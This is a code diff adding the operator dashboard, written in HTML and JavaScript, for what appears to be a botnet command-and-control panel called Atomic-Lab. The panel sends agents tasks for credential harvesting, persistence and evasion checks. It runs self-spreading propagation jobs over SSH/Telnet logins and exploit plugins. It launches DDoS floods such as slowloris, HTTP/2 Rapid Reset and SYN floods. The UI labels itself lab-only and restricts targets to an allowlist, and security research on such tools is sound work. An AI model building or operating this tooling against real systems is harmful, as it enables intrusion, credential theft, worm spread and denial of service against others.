+        <span class="fresh-last" id="fresh-last" hidden>最后更新 <time id="fresh-time">--:--:--</time></span>
+        <span class="fresh-mode" id="fresh-mode">每 3 秒轮询</span>
+      </div>
+    </section>
+    <div class="content">
+      <!-- OVERVIEW -->
+      <section class="view active" id="view-overview">
+        <div class="stats" id="stats"></div>
+        <div class="grid-main">
+          <div class="card"><div class="card-head"><div class="card-title"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><rect x="3" y="4" width="18" height="12" rx="2"/><path d="M8 20h8M12 16v4"/></svg>在线节点 <span class="count" id="ov-agents-count"></span></div><button class="btn" style="padding:5px 10px;font-size:11.5px" onclick="go('agents')">查看全部 →</button></div><div class="card-body table-scroll" id="ov-agents"></div></div>
+          <div class="card"><div class="card-head"><div class="card-title"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M3 12h4l3-8 4 16 3-8h4"/></svg>实时活动 <span class="count">LIVE</span></div><span class="pill green">● streaming</span></div><div class="activity" id="activity"></div></div>
+        </div>
+        <div class="card"><div class="card-head"><div class="card-title"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M9 6h11M9 12h11M9 18h11"/><path d="m3 6 1 1 2-2M3 12l1 1 2-2M3 18l1 1 2-2"/></svg>最近任务 <span class="count" id="ov-tasks-count"></span></div><button class="btn primary" style="padding:6px 12px;font-size:12px" onclick="go('console')">＋ 下发任务</button></div><div class="card-body table-scroll" id="ov-tasks"></div></div>
+      </section>
+      <!-- AGENTS -->
+      <section class="view" id="view-agents">
+        <div class="section-hint">所有通过 TLS/ATM2 网关注册的 Agent。绿色为在线，灰色为历史离线记录；可对在线节点直接下发 ping / telemetry / 只读检查任务。</div>
+        <div class="card"><div class="card-head"><div class="card-title"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><rect x="3" y="4" width="18" height="12" rx="2"/><path d="M8 20h8M12 16v4"/></svg>Agents <span class="count" id="agents-count"></span></div><div class="toolbar"><span class="pill green" id="agents-online-pill">online 0</span><span class="pill gray" id="agents-offline-pill">offline 0</span></div></div><div class="card-body table-scroll" id="agents-table"></div></div>
+      </section>
+      <!-- TASKS -->
+      <section class="view" id="view-tasks">
+        <div class="section-hint">C2 下发给 Agent 的任务账本。点击任意行查看完整 payload / result JSON。任务由 Agent 轮询租约执行并幂等上报。</div>
+        <div class="card"><div class="card-head"><div class="card-title"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M9 6h11M9 12h11M9 18h11"/><path d="m3 6 1 1 2-2M3 12l1 1 2-2M3 18l1 1 2-2"/></svg>任务队列 <span class="count" id="tasks-count"></span></div><div class="toolbar"><div class="tab active" data-filter="all">全部</div><div class="tab" data-filter="succeeded">成功</div><div class="tab" data-filter="active">进行中</div><div class="tab" data-filter="failed">失败/取消</div><button class="btn primary" style="padding:6px 12px;font-size:12px" onclick="go('console')">＋ 下发任务</button></div></div><div class="card-body table-scroll" id="tasks-table"></div></div>
+      </section>
+      <!-- PROPAGATION -->
+      <section class="view" id="view-propagation">
+        <div class="section-hint">Worker 通过 mTLS RPC 领取的传播作业。credential 模式：SSH/Telnet 登录 → 上传投递物 → 远端 sha256 校验 → nohup 启动 → Agent 注册上线。</div>
+        <div class="worker-strip">
+          <div><div class="ws-label">Worker 状态</div><div class="ws-val"><span class="state offline" id="worker-state">OFFLINE</span></div></div>
+          <div><div class="ws-label">Worker ID</div><div class="ws-val" id="worker-id-val">worker-1</div></div>
+          <div><div class="ws-label">PID</div><div class="ws-val" id="worker-pid-val">—</div></div>
+          <div><div class="ws-label">允许范围 (fail-closed)</div><div class="ws-val" id="worker-cidr-val">127.0.0.1/32</div></div>
+          <div><div class="ws-label">投递物</div><div class="ws-val" id="worker-art-val">—</div></div>
+          <div class="spacer"></div>
+          <button class="btn primary" id="worker-start-btn">▶ 启动 Worker</button>
+          <button class="btn" id="worker-stop-btn">■ 停止</button>
+        </div>
+        <div class="console-grid" style="margin-bottom:16px">
+          <div class="card"><div class="card-head"><div class="card-title"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M12 5v14M5 12h14"/></svg>新建传播作业</div></div><div class="card-body pad">
+            <div class="form-grid">
+              <div class="field"><label>作业名称 Name</label><input id="j-name" placeholder="lab-spread-01"></div>
+              <div class="field"><label>模式 Mode</label><select id="j-mode"><option value="credential">credential — 凭据登录传播</option><option value="exploit">exploit — 漏洞插件利用</option><option value="auto">auto — 探测+利用+传播</option></select></div>
+              <div class="field"><label>目标 CIDR</label><input id="j-cidrs" value="127.0.0.1/32"></div>
+              <div class="field"><label>端口 Ports</label><input id="j-ports" value="2222"></div>
+              <div class="field"><label>协议 Protocol</label><select id="j-protocol"><option>ssh</option><option>telnet</option><option>http</option><option>https</option></select></div>
+              <div class="field"><label>并发 Concurrency</label><input id="j-conc" type="number" min="1" max="64" value="1"></div>
+              <div class="field"><label>可选 targets（host:port，逗号分隔）</label><input id="j-targets" placeholder="留空则由 CIDR+端口展开"></div>
+              <div class="field"><label>插件 IDs（exploit/auto）</label><input id="j-plugins" placeholder="例如 V-26-dlink-dir823x-2025-29635"></div>
+              <div class="field span2"><label>可选 artifact 路径提示</label><input id="j-artifact-path" placeholder="留空则用 Worker 本地 -artifact；通常无需填写"></div>
+            </div>
+            <div class="hintline">Worker 启动时用 <span class="mono">-artifact</span> 指定投递物；默认投递已内嵌 C2 配置的 <span class="mono">artifacts/agent-bootstrapped-linux-amd64</span>，目标机上无需再带参数。</div>
+            <label class="check"><input type="checkbox" id="j-checkonly" checked>exploit 模式仅检测（check_only=true，不实际利用；取消勾选才会启用 Exploit 阶段）</label>
+            <button class="btn primary" id="create-job-btn" style="width:100%;justify-content:center;padding:11px;margin-top:8px">＋ 创建传播作业</button>
+          </div></div>
+          <div class="card"><div class="card-head"><div class="card-title"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M4 17l6-6-6-6M12 19h8"/></svg>传播 / Worker 输出</div></div><div class="card-body pad"><div class="out" id="prop-out"><span class="dim">// 等待创建作业或启动 Worker…</span></div><div class="hintline" style="margin-top:10px">Worker 日志尾部</div><div class="out small" id="worker-log"><span class="dim">// worker.log</span></div></div></div>
+        </div>
+        <div class="jobs-grid" id="jobs-grid"></div>
+      </section>
+      <!-- CONSOLE -->
+      <section class="view" id="view-console">
+        <div class="console-grid">
+          <div class="card"><div class="card-head"><div class="card-title"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><rect x="2.5" y="4" width="19" height="16" rx="2"/><path d="m7 9 3 3-3 3M13 15h4"/></svg>下发任务</div></div><div class="card-body pad">
+            <div class="callout"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="9"/><path d="M12 8v5M12 16h.01"/></svg><div>通过 C2 HTTPS API <span class="mono">POST /api/v1/tasks</span> 下发。仅对隔离实验 VM 使用；请求由本机面板后端携带 Bearer Token 转发，Token 不出现在浏览器。</div></div>
+            <div class="field"><label>目标 Agent</label><select id="f-agent"></select></div>
+            <div class="field"><label>任务类型</label><select id="f-type">
+              <option value="ping">ping — 心跳应答</option><option value="telemetry">telemetry — 系统信息</option><option value="noop">noop — 空操作</option><option value="local_privesc_check">local_privesc_check — 只读提权面检查</option><option value="persist_status">persist_status — 查询持久化状态</option><option value="evasion_check">evasion_check — 反分析环境检查</option><option value="harvest_credentials">harvest_credentials — 凭据采集（实验）</option><option value="custom">custom — 自定义类型…</option>
+            </select></div>
+            <div class="field" id="f-custom-wrap" style="display:none"><label>自定义任务类型</label><input id="f-custom" placeholder="例如 keylog_dump / persist_install"></div>
+            <div class="field"><label>Payload (JSON)</label><textarea id="f-payload">{}</textarea><div class="hint">target_selector 会自动带上所选 Agent；payload 可为空对象 {}。破坏性/后渗透任务需 Agent 以 <span class="mono">-enable-post-exploit</span> 启动。</div></div>
+            <div class="templates">
+              <button class="tpl" data-tpl="ping">{}</button>
+              <button class="tpl" data-tpl="persist_status">{"methods":["profile","xdg","cron","rclocal"],"name":"atomic-lab-agent"}</button>
+              <button class="tpl" data-tpl="harvest">{"include_env":true,"max_total_bytes":65536}</button>
+              <button class="tpl" data-tpl="clear">清空</button>
+            </div>
+            <button class="btn primary" id="send-task" style="width:100%;justify-content:center;padding:11px">⚡ 下发任务</button>
+          </div></div>
+          <div class="card"><div class="card-head"><div class="card-title"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M4 17l6-6-6-6M12 19h8"/></svg>C2 响应</div><div class="toolbar"><button class="btn" id="clear-out" style="padding:5px 10px;font-size:11.5px">清空</button></div></div><div class="card-body pad"><div class="out" id="console-out"><span class="dim">// 等待下发任务…</span></div></div></div>
+        </div>
+      </section>
+      <!-- ATTACK / STRESS -->
+      <section class="view" id="view-attack">
+        <div class="section-hint">通过 <span class="mono">attack</span> 任务调用 Agent 内置的 <span class="mono">internal/stress</span> 压测引擎。所有向量强制要求 <span class="mono">allowed_cidrs</span> 白名单（fail-closed），目标必须是白名单内的 IP 字面量/URL；仅用于隔离靶场。</div>
+        <div class="console-grid">
+          <div class="card"><div class="card-head"><div class="card-title"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M13 2 4 14h7l-1 8 9-12h-7l1-8Z"/></svg>DDoS / 压测参数</div><span class="pill amber">LAB ONLY</span></div><div class="card-body pad">
+            <div class="form-grid">
+              <div class="field"><label>执行 Agent</label><select id="atk-agent"></select></div>
+              <div class="field"><label>向量 Vector</label><select id="atk-vector">
+                <optgroup label="HTTP"><option value="http">http — HTTP/1.1 请求洪泛</option><option value="slowloris">slowloris — 慢速头部耗尽</option><option value="slowpost">slowpost — RUDY 慢速 body</option><option value="slowpost-chunked">slowpost-chunked — 分块传输慢速 POST</option><option value="slowread">slowread — SlowRead 慢读连接占用</option></optgroup>
+                <optgroup label="HTTP/2"><option value="http2">http2 — HTTP/2 请求洪泛</option><option value="h2-rapid-reset">h2-rapid-reset — HTTP/2 Rapid Reset</option><option value="h2-continuation">h2-continuation — HTTP/2 CONTINUATION 帧</option><option value="h2-settings">h2-settings — HTTP/2 SETTINGS 帧</option><option value="h2-ping">h2-ping — HTTP/2 PING 帧</option><option value="h2-empty-data">h2-empty-data — HTTP/2 空 DATA 帧</option></optgroup>
+                <optgroup label="L3/L4 直接洪泛"><option value="tcp" selected>tcp — TCP 数据洪泛</option><option value="udp">udp — UDP 数据泛洪</option><option value="dnsq">dnsq — DNS 随机查询洪泛</option></optgroup>
+                <optgroup label="L4 raw"><option value="syn">syn — TCP SYN 洪泛（Linux raw/root）</option><option value="ack">ack — TCP ACK 原始包（IPv4 raw）</option></optgroup>
+                <optgroup label="TLS / 握手"><option value="tls-handshake">tls-handshake — TLS 握手 / ClientHello</option></optgroup>
+                <optgroup label="协议专用 UDP"><option value="teamspeak">teamspeak — TS3 状态查询</option><option value="raknet">raknet — RakNet Unconnected Ping</option><option value="raknet-handshake">raknet-handshake — RakNet OpenConnectionRequest1</option><option value="openvpn">openvpn — OpenVPN HardReset</option><option value="vse">vse — Valve A2S_INFO 查询</option></optgroup>
+              </select><div class="vec-desc" id="vec-desc"></div></div>
+              <div class="field span2"><label>目标 Targets <span class="dim" style="text-transform:none;letter-spacing:0">（URL 向量填完整 http(s):// URL，逗号分隔；其他填 IP:PORT）</span></label><input id="atk-target" value="127.0.0.1:22" spellcheck="false"></div>
+              <div class="field"><label>允许范围 Allowed CIDRs</label><input id="atk-cidrs" value="127.0.0.1/32" spellcheck="false"><div class="hint">fail-closed：目标不在范围内 Agent 直接拒绝。</div></div>
+              <div class="field"><label>保护 IP Protected IPs（可选）</label><input id="atk-protected" placeholder="留空表示不额外保护" spellcheck="false"></div>
+              <div class="field"><label>并发 Concurrency（1–256）</label><input id="atk-conc" type="number" min="1" max="256" value="2"></div>
+              <div class="field"><label>持续秒数 Duration（≤300）</label><input id="atk-duration" type="number" min="1" max="300" value="3"></div>
+              <div class="field"><label>最大尝试 Max Requests（≤10,000,000）</label><input id="atk-maxreq" type="number" min="1" max="10000000" value="50"></div>
+              <div class="field"><label>限速 Rate（次/秒，0=不限）</label><input id="atk-rate" type="number" min="0" max="1000000" value="20"></div>
+              <div class="field"><label>Payload 大小（udp/tcp/http body/slowpost 分片）</label><input id="atk-size" type="number" min="0" max="65507" value="32"><div class="hint">slowpost 上限 256；协议专用向量填 0 用固定报文。</div></div>
+              <div class="field"><label>HTTP Method（http / http2）</label><select id="atk-method"><option>GET</option><option>POST</option><option>HEAD</option><option>PUT</option><option>DELETE</option></select></div>
+              <div class="field"><label>超时 Timeout（ms）</label><input id="atk-timeout" type="number" min="100" max="60000" value="1500"></div>
+              <div class="field"><label>选项</label><label class="check"><input type="checkbox" id="atk-randomize" checked>Randomize headers（http / http2）</label></div>
+              <div class="atk-section span2" data-vectors="http" hidden>
+                <div class="atk-section-title">HTTP CacheBust</div>
+                <div class="form-grid">
+                  <div class="field"><label for="atk-cachebust">CacheBust 模式（http）</label><select id="atk-cachebust"><option value="">off — 关闭</option><option value="query">query — 查询参数</option><option value="path">path — URL 路径</option></select></div>
+                  <div class="field"><label for="atk-cachebust-param">CacheBust 参数名（仅 query）</label><input id="atk-cachebust-param" value="_cb" placeholder="_cb" spellcheck="false" autocomplete="off"></div>
+                  <div class="field"><label for="atk-cachebust-bytes">CacheBust 随机字节数（4–32）</label><input id="atk-cachebust-bytes" type="number" min="4" max="32" step="1" value="8"></div>
+                </div>
+                <div class="hintline" style="margin:0 0 10px">query 在 URL 查询参数追加随机值（默认参数名 _cb）；path 在路径后追加随机段并忽略参数名；随机字节留空或 0 时默认 8。</div>
+              </div>
+              <div class="atk-section span2" data-vectors="dnsq" hidden>
+                <div class="atk-section-title">DNS QNAME / EDNS0</div>
+                <div class="form-grid">
+                  <div class="field span2"><label for="atk-dns-suffix">DNS Suffix（可选固定后缀）</label><input id="atk-dns-suffix" placeholder="lab.example" spellcheck="false" autocomplete="off"><div class="hint">留空保持纯随机 QNAME；填写后随机标签拼在该后缀之前。</div></div>
+                  <div class="field"><label for="atk-dns-labels">DNS 随机标签数（0–3）</label><input id="atk-dns-labels" type="number" min="0" max="3" step="1" value="0"><div class="hint">0 保持旧行为（每次随机 1–3 个标签）。</div></div>
+                  <div class="field"><label>EDNS0</label><label class="check"><input type="checkbox" id="atk-edns0">附加 OPT 伪记录</label></div>
+                  <div class="field"><label for="atk-edns-size">EDNS UDP 大小（512–1232）</label><input id="atk-edns-size" type="number" min="512" max="1232" step="1" value="1232" disabled><div class="hint">仅勾选 EDNS0 时发送；0 等价默认 1232。</div></div>
+                </div>
+                <div class="hintline" style="margin:0 0 10px">固定后缀与随机标签受 DNS 255 字节名长度和 payload_size 预算约束；未启用任何扩展时 dnsq 行为不变。</div>
+              </div>
+              <div class="atk-section span2" data-vectors="tcp" hidden>
+                <div class="atk-section-title">TCP Stream</div>
+                <div class="form-grid">
+                  <div class="field"><label>TCP 模式</label><label class="check"><input type="checkbox" id="atk-tcp-stream">启用 TCP Stream 长连接</label></div>
+                  <div class="field"><label for="atk-tcp-interval">Stream 间隔 ms（0=默认 200）</label><input id="atk-tcp-interval" type="number" min="0" max="60000" step="50" value="200" disabled><div class="hint">显式值须为 50–60000 ms。</div></div>
+                </div>
+                <div class="hintline" style="margin:0 0 10px">关闭时为一次性 TCP 数据洪泛；开启后每连接持续写块，块大小取 payload_size（0→512，最大 65536 字节）。</div>
+              </div>
+              <div class="atk-section span2" data-vectors="slowread" hidden>
+                <div class="atk-section-title">SlowRead</div>
+                <div class="form-grid">
+                  <div class="field"><label for="atk-slowread-bytes">每次读取 body 字节（0–256）</label><input id="atk-slowread-bytes" type="number" min="0" max="256" step="1" value="0"><div class="hint">0 表示读完响应头后完全不读 body。</div></div>
+                  <div class="field"><label for="atk-slowread-interval">读取间隔 ms（0=默认 1000）</label><input id="atk-slowread-interval" type="number" min="0" max="60000" step="100" value="1000"><div class="hint">显式值须为 100–60000 ms。</div></div>
+                  <div class="field span2"><label for="atk-slowread-recvbuf">SO_RCVBUF 字节（可选，0=不改）</label><input id="atk-slowread-recvbuf" type="number" min="0" max="4194304" step="1024" value="0"><div class="hint">非 0 时须为 1024–4194304；部分平台不支持设置接收缓冲区。</div></div>
+                </div>
+                <div class="hintline" style="margin:0 0 10px">slowread 仅支持 http:// URL；payload_size 在此向量下不使用。每工作线程最多保持一条连接。</div>
+              </div>
+              <div class="atk-section span2" data-vectors="slowpost-chunked" hidden>
+                <div class="atk-section-title">Slow POST Chunked</div>
+                <div class="form-grid">
+                  <div class="field span2"><label for="atk-slowpost-interval">分片间隔 slow_post_interval_ms（0=默认 2000，100–60000）</label><input id="atk-slowpost-interval" type="number" min="0" max="60000" step="100" value="2000"><div class="hint">显式值须为 100–60000 ms；0 使用默认 2000 ms。</div></div>
+                </div>
+                <div class="hintline" style="margin:0 0 10px">发送 Transfer-Encoding: chunked 的 POST 头并声明一个超大分块，随后每 interval 滴灌 payload_size 字节（0→1，最大 256），永不写完分块或终止块。目标填 IP:PORT。</div>
+              </div>
+              <div class="atk-section span2" data-vectors="tls-handshake" hidden>
+                <div class="atk-section-title">TLS Handshake</div>
+                <div class="form-grid">
+                  <div class="field"><label for="atk-tls-mode">TLS Handshake 模式</label><select id="atk-tls-mode"><option value="full">full — 完成完整握手</option><option value="clienthello">clienthello — 仅发送 ClientHello 后关闭</option></select></div>
+                  <div class="field"><label for="atk-tls-sni">SNI / 校验名（可选）</label><input id="atk-tls-sni" placeholder="example.com" spellcheck="false" autocomplete="off"><div class="hint">不改变实际拨号的目标 IP。</div></div>
+                  <div class="field"><label for="atk-tls-alpn">ALPN（可选，逗号分隔）</label><input id="atk-tls-alpn" placeholder="h2,http/1.1" spellcheck="false" autocomplete="off"><div class="hint">最多 8 项，每项 1–255 个可打印 ASCII 字符。</div></div>
+                  <div class="field"><label for="atk-tls-ca">CA 文件（可选，PEM）</label><input id="atk-tls-ca" placeholder="/path/to/ca.pem" spellcheck="false" autocomplete="off"><div class="hint">Agent 主机上的文件路径；仅追加可信根，不关闭证书校验。</div></div>
+                </div>
+                <div class="hintline" style="margin:0 0 10px">目标填 IP:PORT。full 完成 TLS 握手后关闭；clienthello 在首次成功写入 ClientHello 后即中止。TLS 最低版本 1.2，证书校验始终开启。</div>
+              </div>
+              <div class="atk-section span2" data-vectors="http2 h2-rapid-reset h2-continuation h2-settings h2-ping h2-empty-data" hidden>
+                <div class="atk-section-title">HTTP/2</div>
+                <div class="form-grid">
+                  <div class="field"><label for="atk-h2-mode">HTTP/2 模式 h2_mode</label><select id="atk-h2-mode"><option value="h2c-prior">h2c-prior — h2c 明文先验（http://）</option><option value="tls-alpn">tls-alpn — TLS ALPN h2（https://）</option></select><div class="hint">h2c-prior 仅匹配 http://；tls-alpn 仅匹配 https:// 且证书始终校验。</div></div>
+                  <div class="field" data-h2-cont hidden><label for="atk-h2-cont-frames">CONTINUATION 帧数 h2_continuation_frames（0=默认 16，1–128）</label><input id="atk-h2-cont-frames" type="number" min="0" max="128" step="1" value="16"><div class="hint">仅 h2-continuation 使用；0 使用默认 16。</div></div>
+                  <div class="field" data-h2-cont hidden><label for="atk-h2-frame-bytes">CONTINUATION 每帧字节 h2_frame_bytes（0=默认 1024，1–16384）</label><input id="atk-h2-frame-bytes" type="number" min="0" max="16384" step="1" value="1024"><div class="hint">仅 h2-continuation 使用；0 使用默认 1024。</div></div>
+                  <div class="field" data-h2-tls hidden><label for="atk-h2-sni">SNI / 校验名（可选）</label><input id="atk-h2-sni" placeholder="example.com" spellcheck="false" autocomplete="off"><div class="hint">不改变实际拨号的目标 IP。</div></div>
+                  <div class="field" data-h2-tls hidden><label for="atk-h2-ca">CA 文件（可选，PEM）</label><input id="atk-h2-ca" placeholder="/path/to/ca.pem" spellcheck="false" autocomplete="off"><div class="hint">Agent 主机上的文件路径；仅追加可信根，不关闭证书校验。</div></div>
+                  <div class="field span2" data-h2-tls hidden><label>ALPN</label><div class="fixed-field"><strong>h2</strong><span>固定为 h2（由 HTTP/2 向量强制）</span></div></div>
+                </div>
+                <div class="hintline" style="margin:0 0 10px">h2_mode 必须与 URL 协议一致；h2c-prior 不发送任何 TLS 选项。h2_continuation_frames × h2_frame_bytes ≤ 65472，且仅 h2-continuation 可用。http2 基线支持 method / randomize / payload_size（body 0–1048576）；帧向量忽略这些字段。</div>
+              </div>
+            </div>
+            <div class="callout" style="margin-bottom:12px"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 9v4M12 17h.01"/><path d="M10.3 3.9 2.6 17.4A2 2 0 0 0 4.3 20h15.4a2 2 0 0 0 1.7-2.6L13.7 3.9a2 2 0 0 0-3.4 0Z"/></svg><div>Agent 需带 <span class="mono">-enable-post-exploit</span> 启动（vm-persist-1 已启用）。<span class="mono">syn</span> / <span class="mono">ack</span> 需要 Linux + root/CAP_NET_RAW（ack 仅 IPv4）。请只打白名单内的实验 VM；公网/真实局域网目标会被 Scope 拒绝。</div></div>
+            <button class="btn primary" id="send-attack" style="width:100%;justify-content:center;padding:11px">⚡ 开始压测</button>
+          </div></div>
+          <div class="card"><div class="card-head"><div class="card-title"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M4 17l6-6-6-6M12 19h8"/></svg>压测响应</div><div class="toolbar"><button class="btn" id="clear-attack-out" style="padding:5px 10px;font-size:11.5px">清空</button></div></div><div class="card-body pad"><div class="out small" id="attack-out"><span class="dim">// 等待下发压测任务…</span></div><div class="hintline" style="margin-top:14px">攻击任务记录（type=attack）</div><div class="table-scroll" id="attack-tasks" style="max-height:290px;overflow:auto"></div></div></div>
+        </div>
+      </section>
+    </div>
+  </main>
+</div>
+<div class="modal-back" id="modal"><div class="modal"><div class="modal-head"><div class="modal-title" id="modal-title">任务详情</div><button class="modal-x" id="modal-x">×</button></div><div class="modal-body" id="modal-body"></div></div></div>
+<dialog id="palette" class="palette-dialog" aria-labelledby="palette-title">
+  <h2 id="palette-title" class="sr-only">命令面板</h2>
+  <div class="palette-head">
+    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" aria-hidden="true"><circle cx="11" cy="11" r="6.5"/><path d="m16 16 4.5 4.5"/></svg>
+    <input id="palette-input" class="palette-input" type="text" role="combobox" aria-labelledby="palette-title" aria-expanded="true" aria-controls="palette-list" aria-autocomplete="list" aria-activedescendant="" autocomplete="off" spellcheck="false" placeholder="搜索页面、Agent、任务，或输入命令…">
+    <kbd class="palette-esc">Esc</kbd>
+  </div>
+  <div class="palette-body">
+    <div class="palette-empty" id="palette-empty" hidden>没有匹配的命令或对象</div>
+    <div id="palette-list" role="listbox" aria-labelledby="palette-title"></div>
+  </div>
+  <div class="palette-foot"><span><kbd>↑</kbd><kbd>↓</kbd>选择</span><span><kbd>Enter</kbd>执行</span><span><kbd>Esc</kbd>关闭</span></div>
+</dialog>
+<div class="toast-wrap" id="toasts"></div>
+<script>
+const $=s=>document.querySelector(s), $$=s=>document.querySelectorAll(s);
+let state=null, taskFilter='all', selectedAgent=null;
+let pollInFlight=false, pollFailures=0, lastSuccessAt=null, connectionState='connecting';
+const TITLES={overview:['总览 Overview','Atomic-Lab 控制中心 · 实时态势'],agents:['受控节点 Agents','已注册终端与在线状态'],tasks:['任务队列 Tasks','任务账本 · 租约 · 幂等上报'],propagation:['传播作业 Propagation','凭据传播 · 横向移动 · 自动投递'],console:['任务控制台 Console','向受控节点下发操作']};
+const esc=s=>String(s??'').replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+const pad=n=>String(n).padStart(2,'0');
+function fmtUnix(u){if(!u)return '—';const d=new Date(u*1000);return `${pad(d.getMonth()+1)}-${pad(d.getDate())} ${pad(d.getHours())}:${pad(d.getMinutes())}:${pad(d.getSeconds())}`}
+function ago(u){if(!u)return '';const s=Math.max(0,Math.floor(Date.now()/1000-u));if(s<60)return s+'s ago';if(s<3600)return Math.floor(s/60)+'m ago';if(s<86400)return Math.floor(s/3600)+'h ago';return Math.floor(s/86400)+'d ago'}
+function stateCls(s){s=String(s||'').toLowerCase();if(['online','succeeded','completed','ok'].includes(s))return 'online';if(['offline','cancelled','failed','error'].includes(s))return 'offline';if(['assigned','running','in_progress','leased'].includes(s))return 'assigned';return 'pending'}
+function toast(msg,err){const el=document.createElement('div');el.className='toast'+(err?' err':'');el.textContent=msg;$('#toasts').appendChild(el);setTimeout(()=>{el.style.opacity='0';el.style.transition='.3s';setTimeout(()=>el.remove(),320)},3200)}
+function go(view){if(!TITLES[view])view='overview';$$('.nav-item').forEach(n=>n.classList.toggle('active',n.dataset.view===view));$$('.view').forEach(v=>v.classList.toggle('active',v.id==='view-'+view));$('#page-title').textContent=TITLES[view][0];$('#page-sub').textContent=TITLES[view][1]}
+$$('.nav-item').forEach(n=>n.onclick=()=>go(n.dataset.view));
+function goTasksFilter(filter){go('tasks');taskFilter=filter||'all';$$('.tab').forEach(x=>x.classList.toggle('active',x.dataset.filter===taskFilter));if(state)renderTasks()}
+document.addEventListener('click',e=>{const b=e.target.closest('#health-strip [data-goto]');if(!b)return;const target=b.dataset.goto;if(target==='tasks-failed')goTasksFilter('failed');else go(target)});
+function geoCell(a){const g=a.geo||{};const l=(window.AtomicI18n&&window.AtomicI18n.lang)||'zh-CN';let name=g.country||'未知';let sub=[g.region,g.city,g.isp].filter(Boolean).join(' · ');if(g.kind==='local'||g.kind==='private'){const names={'zh-CN':g.kind==='local'?'本地 / 内网':'内网 / LAN','en':g.kind==='local'?'Local / Loopback':'Private / LAN','ja':g.kind==='local'?'ローカル / ループバック':'プライベート / LAN','ko':g.kind==='local'?'로컬 / 루프백':'사설 / LAN','ru':g.kind==='local'?'Локально / Loopback':'Частная сеть / LAN','es':g.kind==='local'?'Local / Loopback':'Privada / LAN'};name=names[l]||name;sub=g.kind==='local'?(l==='zh-CN'?'回环地址 · QEMU SLIRP':'Loopback · QEMU SLIRP'):(g.region||'Private address')}else if(g.code&&g.code.length===2){try{const dn=new Intl.DisplayNames([l],{type:'region'});name=dn.of(g.code)||name}catch(e){}}return `<td><div class="geo-cell"><span class="geo-flag">${esc(g.flag||'🌐')}</span><div><div class="geo-name">${esc(name)}</div><div class="geo-sub" title="${esc(sub)}">${esc(sub||g.code||'—')}</div></div></div></td>`}
+function agentRow(a,compact){const online=a.online||a.state==='online';const av=(a.agent_id||'?').slice(0,2).toUpperCase();return `<tr data-agent-row="${esc(a.agent_id)}"><td><div class="agent-cell"><div class="avatar ${online?'':'off'}">${esc(av)}</div><div><div class="agent-id">${esc(a.agent_id)}</div><div class="agent-meta mono">src ${esc(a.source_ip)} · ${esc(a.os)}/${esc(a.arch)}</div></div></div></td>${geoCell(a)}<td><span class="state ${online?'online':'offline'}">${online?'ONLINE':'OFFLINE'}</span></td><td class="mono muted">v${esc(a.agent_version)}</td><td class="mono muted">${esc(fmtUnix(a.last_seen))}${compact?'':' <span class="dim">('+esc(ago(a.last_seen))+')</span>'}</td>${compact?'':`<td><div class="actions"><button class="mini-btn" data-act="ping" data-agent="${esc(a.agent_id)}">Ping</button><button class="mini-btn" data-act="telemetry" data-agent="${esc(a.agent_id)}">Telemetry</button><button class="mini-btn" data-act="local_privesc_check" data-agent="${esc(a.agent_id)}">Info</button></div></td>`}</tr>`}
+function renderAgents(){const arr=[...(state.agents||[])].sort((a,b)=>(b.online?1:0)-(a.online?1:0)||b.last_seen-a.last_seen);const on=arr.filter(a=>a.online||a.state==='online').length;$('#badge-online').textContent=on;$('#agents-online-pill').textContent='online '+on;$('#agents-offline-pill').textContent='offline '+(arr.length-on);$('#agents-count').textContent=arr.length+' total';$('#ov-agents-count').textContent=on+' online / '+arr.length+' total';
+ const head=`<table><thead><tr><th>Agent</th><th>状态</th><th>版本</th><th>最后心跳</th>${'<th>快捷操作</th>'.replace('x','x')}</tr></thead><tbody>`;
+ $('#agents-table').innerHTML=arr.length?`<table><thead><tr><th>Agent</th><th>国家/地区</th><th>状态</th><th>版本</th><th>最后心跳</th><th>快捷操作</th></tr></thead><tbody>${arr.map(a=>agentRow(a,false)).join('')}</tbody></table>`:'<div class="empty">暂无 Agent 注册</div>';
+ $('#ov-agents').innerHTML=arr.length?`<table><thead><tr><th>Agent</th><th>国家/地区</th><th>状态</th><th>版本</th><th>最后心跳</th></tr></thead><tbody>${arr.map(a=>agentRow(a,true)).join('')}</tbody></table>`:'<div class="empty">暂无 Agent 注册</div>';}
+function taskRow(t,compact){const res=t.result?JSON.stringify(t.result):(t.error_code||'');return `<tr data-task="${esc(t.id)}" style="cursor:pointer"><td class="mono" title="${esc(t.id)}">${esc(String(t.id||'').slice(0,10))}</td><td><span class="pill ${t.type==='persist_install'?'purple':t.type==='local_privesc_check'?'cyan':'gray'}">${esc(t.type)}</span></td><td class="mono muted">${esc(t.target_selector||'—')}</td><td><span class="state ${stateCls(t.state)}">${esc(t.state)}</span></td><td class="mono muted">${esc(fmtUnix(t.created_at))}</td><td class="mono muted" title="${esc(res)}" style="max-width:280px;overflow:hidden;text-overflow:ellipsis">${esc(res||'—')}</td></tr>`}
